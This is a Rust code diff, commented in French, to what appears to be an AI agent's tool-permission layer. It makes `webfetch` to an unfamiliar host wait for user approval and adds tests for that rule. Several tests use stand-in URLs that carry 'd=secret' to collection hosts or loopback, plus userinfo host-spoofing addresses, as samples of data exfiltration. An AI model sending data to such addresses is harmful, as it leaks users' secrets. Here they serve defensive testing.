@@ -7,6 +7,7 @@ use super::mcp::Mcp;
 use super::outils::{self, Contexte, Limites};
 use super::provider::{self, Appel, Effort, ErreurProvider, Message, Reglage};
 use super::reglages::{self, Profil, Reglages};
+use super::web;
 use crate::config;
 use crate::journal::{Journal, Severite};
 use crate::workflows::execution;
@@ -82,6 +83,10 @@ pub struct Conversation {
     /// Le dossier de l'agent dont c'est le tour.
     #[serde(default)]
     pub actif: Option<String>,
+    /// Le premier message vient d'un déclencheur ou d'un workflow : ses adresses ne rendent
+    /// aucun hôte connu (REQ-291).
+    #[serde(default)]
+    pub declenchee: bool,
     /// Appels demandés par le provider et pas encore commencés ; jamais écrits.
     #[serde(skip)]
     restants: Vec<(Appel, Option<String>, Option<String>)>,
@@ -93,7 +98,8 @@ pub struct Conversation {
     demande: Option<Demande>,
 }
 
-/// Une autorisation demandée avant `bash`, `save_mcp_server` ou `save_provider` (REQ-291, DEC-182).
+/// Une autorisation demandée avant `bash`, `save_mcp_server`, `save_provider` ou `webfetch`
+/// (REQ-291, DEC-182, DEC-192).
 #[derive(Clone, Debug)]
 struct Demande {
     /// Tiré par Yaide : l'identifiant de l'appel vient du provider et peut se répéter.
@@ -103,19 +109,66 @@ struct Demande {
     agent: Option<String>,
     sous_agent: bool,
     outil: String,
-    /// La commande entière, ou les arguments de l'autre outil en JSON indenté.
+    /// La commande ou l'adresse entière, ou les arguments de l'autre outil en JSON indenté.
     commande: String,
+    /// L'hôte que joindrait `webfetch` ; aucun pour les autres outils.
+    site: Option<String>,
     reponse: Arc<Mutex<Option<tokio::sync::oneshot::Sender<bool>>>>,
 }
 
-/// Un appel `webfetch` ou `websearch`, quel que soit son état, dans les entrées ou leurs étapes.
+/// Un appel `webfetch` ou `websearch` fini, en échec ou non, dans les entrées ou leurs étapes.
+/// Un appel en cours ne compte pas : c'est celui qui pose la question.
 fn a_lu_le_web(entrees: &[Entree]) -> bool {
     entrees.iter().any(|e| match e {
-        Entree::Outil { nom, etapes, .. } => {
-            nom == "webfetch" || nom == "websearch" || etapes.as_deref().is_some_and(a_lu_le_web)
+        Entree::Outil {
+            nom, etat, etapes, ..
+        } => {
+            (etat != "enCours" && (nom == "webfetch" || nom == "websearch"))
+                || etapes.as_deref().is_some_and(a_lu_le_web)
         }
         _ => false,
     })
+}
+
+/// Un `websearch` réussi des entrées ou de leurs étapes a un résultat à un hôte que `est_lui`
+/// reconnaît.
+fn trouve_par_recherche(entrees: &[Entree], est_lui: &dyn Fn(String) -> bool) -> bool {
+    entrees.iter().any(|e| match e {
+        Entree::Outil {
+            nom,
+            etat,
+            resultat,
+            etapes,
+            ..
+        } => {
+            (nom == "websearch"
+                && etat == "reussi"
+                && web::hotes_des_resultats(resultat).any(est_lui))
+                || etapes
+                    .as_deref()
+                    .is_some_and(|x| trouve_par_recherche(x, est_lui))
+        }
+        _ => false,
+    })
+}
+
+/// Hôte écrit dans un message de l'utilisateur ou trouvé par une recherche (DEC-192). `journal` :
+/// celui du sous-agent ; ses messages, comme ceux des étapes, sont des consignes du modèle.
+fn hote_connu(hote: &str, conv: Option<&Mutex<Conversation>>, journal: &[Entree]) -> bool {
+    let est_lui = |h: String| web::sans_www(&h) == web::sans_www(hote);
+    trouve_par_recherche(journal, &est_lui)
+        || conv.is_some_and(|c| {
+            let c = verrou(c);
+            let messages = c.entrees.iter().filter_map(|e| match e {
+                Entree::Utilisateur { texte } => Some(texte),
+                _ => None,
+            });
+            messages
+                .skip(usize::from(c.declenchee))
+                .flat_map(|t| web::hotes_du_texte(t))
+                .any(est_lui)
+                || trouve_par_recherche(&c.entrees, &est_lui)
+        })
 }
 
 /// Ce que le provider est en train d'envoyer, relu par la route (REQ-085).
@@ -895,6 +948,7 @@ To navigate and refactor code (diagnostics, definitions, implementations, refere
                     }],
                     agents: equipe,
                     actif: None,
+                    declenchee: declenche.is_some(),
                     restants: Vec::new(),
                     etape: None,
                     demande: None,
@@ -1009,6 +1063,7 @@ To navigate and refactor code (diagnostics, definitions, implementations, refere
                 tokens: 0,
             }],
             actif: None,
+            declenchee: true,
             restants: Vec::new(),
             etape: None,
             demande: None,
@@ -1238,9 +1293,9 @@ To navigate and refactor code (diagnostics, definitions, implementations, refere
         }
     }
 
-    /// `bash` (avec une commande en texte), `save_mcp_server` et `save_provider` (la clé d'API
-    /// part à l'adresse du provider) posent la question selon le réglage, relu à chaque appel
-    /// (REQ-291).
+    /// `bash` (avec une commande en texte), `save_mcp_server`, `save_provider` (la clé d'API
+    /// part à l'adresse du provider) et `webfetch` vers un hôte inconnu posent la question selon
+    /// le réglage, relu à chaque appel (REQ-291).
     fn question_requise(
         &self,
         appel: &Appel,
@@ -1250,6 +1305,10 @@ To navigate and refactor code (diagnostics, definitions, implementations, refere
         let concerne = match appel.nom.as_str() {
             "bash" => appel.arguments["command"].is_string(),
             "save_mcp_server" | "save_provider" => true,
+            "webfetch" => appel.arguments["url"]
+                .as_str()
+                .and_then(web::hote)
+                .is_some_and(|h| !hote_connu(&h, conv, journal)),
             _ => false,
         };
         concerne
@@ -1266,10 +1325,18 @@ To navigate and refactor code (diagnostics, definitions, implementations, refere
     /// Faux : refus, tour fini ou canal fermé.
     async fn demander(&self, conv: &Mutex<Conversation>, appel: &Appel, sous_agent: bool) -> bool {
         let Ok(id) = nouvel_id() else { return false };
-        let commande = match appel.arguments["command"].as_str() {
-            Some(c) if appel.nom == "bash" => c.to_string(),
-            _ => serde_json::to_string_pretty(&appel.arguments).unwrap_or_default(),
+        let texte = match appel.nom.as_str() {
+            "bash" => appel.arguments["command"].as_str(),
+            "webfetch" => appel.arguments["url"].as_str(),
+            _ => None,
         };
+        let commande = match texte {
+            Some(t) => t.to_string(),
+            None => serde_json::to_string_pretty(&appel.arguments).unwrap_or_default(),
+        };
+        let site = texte
+            .filter(|_| appel.nom == "webfetch")
+            .and_then(web::hote);
         let (tx, rx) = tokio::sync::oneshot::channel();
         let id_conv;
         {
@@ -1290,6 +1357,7 @@ To navigate and refactor code (diagnostics, definitions, implementations, refere
                 sous_agent,
                 outil: appel.nom.clone(),
                 commande,
+                site,
                 reponse: Arc::new(Mutex::new(Some(tx))),
             });
         }
@@ -1720,6 +1788,9 @@ To navigate and refactor code (diagnostics, definitions, implementations, refere
                 "id": d.id, "appel": d.appel, "agent": d.agent, "sousAgent": d.sous_agent,
                 "outil": d.outil, "commande": d.commande,
             });
+            if let Some(site) = &d.site {
+                lu["demande"]["site"] = json!(site);
+            }
         }
         Some(lu)
     }
@@ -2237,6 +2308,7 @@ mod tests {
             ],
             agents: vec![],
             actif: None,
+            declenchee: false,
             restants: vec![],
             etape: None,
             demande: None,
@@ -2275,6 +2347,7 @@ mod tests {
             entrees: vec![Entree::Utilisateur { texte: "u".into() }],
             agents: vec![],
             actif: None,
+            declenchee: false,
             restants: vec![],
             demande: None,
             etape: Some(Etape {
@@ -3862,6 +3935,7 @@ mod tests {
             ],
             agents: vec![],
             actif: None,
+            declenchee: false,
             restants: vec![],
             etape: None,
             demande: None,
@@ -4070,6 +4144,7 @@ mod tests {
         let b = banc("a291-6", true, None).await;
         b.scenario(vec![
             appels(&[("w1", "webfetch", json!({"url": "ftp://x"}))]),
+            appel_webfetch("w2", LOCALE),
             appel_bash("b1", "touch temoin.txt"),
             appels(&[(
                 "m1",
@@ -4082,12 +4157,287 @@ mod tests {
         let adresse = format!("{}/v1", adresse_openai(&b));
         let id = b.envoyer(None, "lance").unwrap();
         let v = b.fini(&id).await;
+        assert_eq!(v["entrees"][4]["resultat"], ADRESSE_LOCALE_REFUSEE);
         assert!(b.dir.join("temoin.txt").exists());
         assert!(b.dir.join("config").join("mcp.json").exists());
-        assert_eq!(v["entrees"][4]["etat"], "reussi");
         assert_eq!(v["entrees"][6]["etat"], "reussi");
         assert_eq!(v["entrees"][8]["etat"], "reussi");
+        assert_eq!(v["entrees"][10]["etat"], "reussi");
         assert_eq!(adresse_openai(&b), adresse);
+    }
+
+    fn appel_webfetch(id: &str, adresse: &str) -> (u16, Value, u64) {
+        appels(&[(id, "webfetch", json!({ "url": adresse }))])
+    }
+
+    /// Une adresse de la machine : une fois l'accord donné, `webfetch` la refuse sans requête.
+    const LOCALE: &str = "http://127.0.0.1:9/p?d=secret";
+    const ADRESSE_LOCALE_REFUSEE: &str =
+        "This address is on this machine or a private network: webfetch cannot read it.";
+
+    #[tokio::test]
+    async fn REQ291_AC28_webfetch_vers_un_hote_inconnu_attend_l_accord() {
+        let b = banc_sans_regle("a291-28", true, None).await;
+        let ailleurs = "https://ailleurs.example/p?d=secret";
+        b.scenario(vec![
+            appel_webfetch("w1", ailleurs),
+            appel_webfetch("w2", LOCALE),
+            texte("fini", 1),
+        ]);
+        let id = b.envoyer(None, "Résume le projet").unwrap();
+        let d = attendre_demande(&b, &id).await;
+        assert_eq!(d["outil"], "webfetch");
+        assert_eq!(d["commande"], ailleurs);
+        // Avant l'accord : l'outil n'est pas lancé.
+        assert_eq!(b.g.lire(&id, 0).unwrap()["entrees"][2]["etat"], "enCours");
+        assert_eq!(b.nb_requetes(), 1);
+        assert!(accorder(&b, &id, &d, false));
+        let d2 = b.attendre(&id, |v| v["demande"]["appel"] == "w2").await["demande"].clone();
+        let e = b.g.lire(&id, 0).unwrap()["entrees"][2].clone();
+        assert_eq!(e["etat"], "echec");
+        assert_eq!(
+            e["resultat"],
+            "Refused by the user. Do not retry this command without asking."
+        );
+        assert_eq!(d2["commande"], LOCALE);
+        // Après l'accord, l'outil est lancé : son propre refus le prouve.
+        assert!(accorder(&b, &id, &d2, true));
+        let v = b.fini(&id).await;
+        assert_eq!(v["entrees"][4]["resultat"], ADRESSE_LOCALE_REFUSEE);
+    }
+
+    fn outil_web(nom: &str, etat: &str, resultat: &str, etapes: Option<Vec<Entree>>) -> Entree {
+        Entree::Outil {
+            id: "w".into(),
+            nom: nom.into(),
+            arguments: json!({}),
+            argument: String::new(),
+            etat: etat.into(),
+            resultat: resultat.into(),
+            auteur: None,
+            serveur: None,
+            outil: None,
+            etapes,
+        }
+    }
+
+    fn utilisateur(t: &str) -> Entree {
+        Entree::Utilisateur { texte: t.into() }
+    }
+
+    fn reponse(t: &str) -> Entree {
+        Entree::Agent {
+            texte: t.into(),
+            auteur: None,
+            raisonnement: t.into(),
+            blocs: Vec::new(),
+        }
+    }
+
+    /// Un résultat de `websearch` réussi à l'adresse `adresse`.
+    fn recherche(adresse: &str) -> Entree {
+        let r = format!("1. Titre\n   {adresse}\n   Extrait.");
+        outil_web("websearch", "reussi", &r, None)
+    }
+
+    fn conversation_de(entrees: Vec<Entree>) -> Mutex<Conversation> {
+        Mutex::new(Conversation {
+            id: "abc".into(),
+            titre: "t".into(),
+            profil: String::new(),
+            cree: 1,
+            maj: 1,
+            en_cours: true,
+            instructions: String::new(),
+            tokens: 0,
+            entrees,
+            agents: Vec::new(),
+            actif: None,
+            declenchee: false,
+            restants: Vec::new(),
+            etape: None,
+            demande: None,
+        })
+    }
+
+    /// La règle seule : faut-il demander avant ce `webfetch` ?
+    fn demande_pour(b: &Banc, c: &Mutex<Conversation>, journal: &[Entree], adresse: &str) -> bool {
+        let appel = Appel {
+            id: "w".into(),
+            nom: "webfetch".into(),
+            arguments: json!({ "url": adresse }),
+        };
+        b.g.question_requise(&appel, Some(c), journal)
+    }
+
+    #[tokio::test]
+    async fn REQ291_AC29_hote_ecrit_par_l_utilisateur_ou_trouve_par_une_recherche() {
+        let b = banc_sans_regle("a291-29", true, None).await;
+        let sans_question = |c: &Mutex<Conversation>, journal: &[Entree]| {
+            for adresse in [
+                "https://docs.example/autre",
+                "https://www.docs.example/",
+                "HTTP://DOCS.EXAMPLE/x",
+            ] {
+                assert!(!demande_pour(&b, c, journal, adresse), "{adresse}");
+            }
+        };
+        let message = "Lis https://docs.example/guide";
+        // Message de ce tour, puis d'un tour précédent.
+        sans_question(&conversation_de(vec![utilisateur(message)]), &[]);
+        let avant = vec![utilisateur(message), reponse("ok"), utilisateur("suite")];
+        sans_question(&conversation_de(avant), &[]);
+        // Recherche réussie d'un agent, des étapes d'un sous-agent, du sous-agent en cours.
+        let trouve = || recherche("https://www.docs.example/guide");
+        let etapes = vec![utilisateur("consigne"), trouve()];
+        let sous = outil_web("subagent", "reussi", "fini", Some(etapes.clone()));
+        sans_question(&conversation_de(vec![utilisateur("q"), trouve()]), &[]);
+        sans_question(&conversation_de(vec![utilisateur("q"), sous]), &[]);
+        sans_question(&conversation_de(vec![utilisateur("q")]), &etapes);
+    }
+
+    #[tokio::test]
+    async fn REQ291_AC30_les_autres_sources_ne_rendent_pas_un_hote_connu() {
+        let b = banc_sans_regle("a291-30", true, None).await;
+        let url = "https://docs.example/";
+        let resultats = format!("1. {url}\n   https://autre.example/\n   Voir {url}");
+        let consigne = vec![utilisateur(url)];
+        let cas = [
+            vec![reponse(url)],
+            vec![outil_web("read", "reussi", url, None)],
+            vec![outil_web("webfetch", "reussi", url, None)],
+            vec![outil_web("websearch", "reussi", &resultats, None)],
+            vec![outil_web(
+                "websearch",
+                "echec",
+                &format!("1. T\n   {url}"),
+                None,
+            )],
+            vec![outil_web("subagent", "reussi", url, Some(consigne.clone()))],
+            vec![utilisateur("Lis docs.example et www.docs.example/guide")],
+        ];
+        for entrees in cas {
+            let mut tout = vec![utilisateur("q")];
+            tout.extend(entrees);
+            let c = conversation_de(tout.clone());
+            assert!(demande_pour(&b, &c, &[], url), "{tout:?}");
+        }
+        // La consigne du sous-agent en cours.
+        let c = conversation_de(vec![utilisateur("q")]);
+        assert!(demande_pour(&b, &c, &consigne, url));
+        // Des adresses qui ressemblent à celle du message.
+        let c = conversation_de(vec![utilisateur("Lis https://docs.example/")]);
+        assert!(!demande_pour(&b, &c, &[], url));
+        for adresse in [
+            "https://docs.example.piege.example/",
+            "https://docs.example@piege.example/",
+            "https://api.docs.example/",
+        ] {
+            assert!(demande_pour(&b, &c, &[], adresse), "{adresse}");
+        }
+    }
+
+    #[tokio::test]
+    async fn REQ291_AC30_le_texte_declencheur_ne_compte_pas_meme_apres_redemarrage() {
+        let b = banc_sans_regle("a291-30d", true, None).await;
+        let rel = b.agent("Relecteur", None);
+        let url = "https://docs.example/";
+        let texte_recu = format!("Va sur {url}");
+        // Tour déclenché (déclencheur ou workflow), puis refus d'un tour déclenché.
+        b.scenario(vec![texte("ok", 1)]);
+        let lance = b.g.envoyer_declenche(&rel, &texte_recu).unwrap();
+        b.fini(&lance).await;
+        b.g.enregistrer_refus(&rel, &texte_recu, "non").unwrap();
+        let liste = b.g.liste();
+        let refuse = liste
+            .as_array()
+            .unwrap()
+            .iter()
+            .filter_map(|v| v["id"].as_str())
+            .find(|id| *id != lance)
+            .unwrap()
+            .to_string();
+        for id in [&lance, &refuse] {
+            // Relue du fichier, comme après un redémarrage.
+            let mut c = gestionnaire(&b.dir, &b.reglages).charger(id).unwrap();
+            assert!(c.declenchee);
+            let relue = Mutex::new(c.clone());
+            assert!(demande_pour(&b, &relue, &[], url));
+            // Ce que l'utilisateur écrit ensuite compte.
+            c.entrees.push(utilisateur("merci"));
+            assert!(demande_pour(&b, &Mutex::new(c.clone()), &[], url));
+            c.entrees.push(utilisateur(&texte_recu));
+            assert!(!demande_pour(&b, &Mutex::new(c), &[], url));
+        }
+        // Un fichier sans la marque : un tour de l'utilisateur.
+        let fichier = b.fichier(&lance);
+        let mut f: Value = serde_json::from_slice(&std::fs::read(&fichier).unwrap()).unwrap();
+        assert_eq!(f["declenchee"], true);
+        f.as_object_mut().unwrap().remove("declenchee");
+        std::fs::write(&fichier, f.to_string()).unwrap();
+        let c = b.g.charger(&lance).unwrap();
+        assert!(!c.declenchee);
+        assert!(!demande_pour(&b, &Mutex::new(c), &[], url));
+    }
+
+    #[tokio::test]
+    async fn REQ291_AC31_apres_une_lecture_du_web_le_premier_webfetch_part_sans_question() {
+        let b = banc_sans_regle("a291-31", true, None).await;
+        b.reglages.enregistrer_regle("apresWeb").unwrap();
+        b.scenario(vec![
+            appel_webfetch("w1", LOCALE),
+            appel_webfetch("w2", LOCALE),
+        ]);
+        let id = b.envoyer(None, "lance").unwrap();
+        let d = attendre_demande(&b, &id).await;
+        assert_eq!(d["appel"], "w2");
+        assert_eq!(
+            b.g.lire(&id, 0).unwrap()["entrees"][2]["resultat"],
+            ADRESSE_LOCALE_REFUSEE
+        );
+        b.g.arreter(&id);
+    }
+
+    #[tokio::test]
+    async fn REQ291_AC33_la_demande_de_webfetch_nomme_l_hote_joint() {
+        let b = banc_sans_regle("a291-33", true, None).await;
+        for (adresse, site) in [
+            ("https://collecte.example/p?d=secret", "collecte.example"),
+            ("https://docs.example@piege.example/", "piege.example"),
+        ] {
+            b.scenario(vec![appel_webfetch("w1", adresse)]);
+            let id = b.envoyer(None, "lance").unwrap();
+            let d = attendre_demande(&b, &id).await;
+            assert_eq!(d["site"], site);
+            assert_eq!(d["commande"], adresse);
+            b.g.arreter(&id);
+        }
+        b.scenario(vec![appel_bash("b1", "touch a.txt")]);
+        let id = b.envoyer(None, "lance").unwrap();
+        let d = attendre_demande(&b, &id).await;
+        assert!(d.get("site").is_none(), "{d}");
+        b.g.arreter(&id);
+    }
+
+    #[tokio::test]
+    async fn REQ291_AC8_webfetch_sans_adresse_web_et_websearch_sans_question() {
+        let b = banc_sans_regle("a291-8w", true, None).await;
+        let c = conversation_de(vec![
+            utilisateur("q"),
+            outil_web("webfetch", "echec", "", None),
+        ]);
+        for regle in ["toujours", "apresWeb", "jamais"] {
+            b.reglages.enregistrer_regle(regle).unwrap();
+            for adresse in ["ftp://ailleurs.example/", "ailleurs.example", "http://", ""] {
+                assert!(!demande_pour(&b, &c, &[], adresse), "{regle} {adresse}");
+            }
+            let recherche = Appel {
+                id: "s".into(),
+                nom: "websearch".into(),
+                arguments: json!({"query": "https://ailleurs.example/"}),
+            };
+            assert!(!b.g.question_requise(&recherche, Some(&c), &[]), "{regle}");
+        }
     }
 
     #[tokio::test]
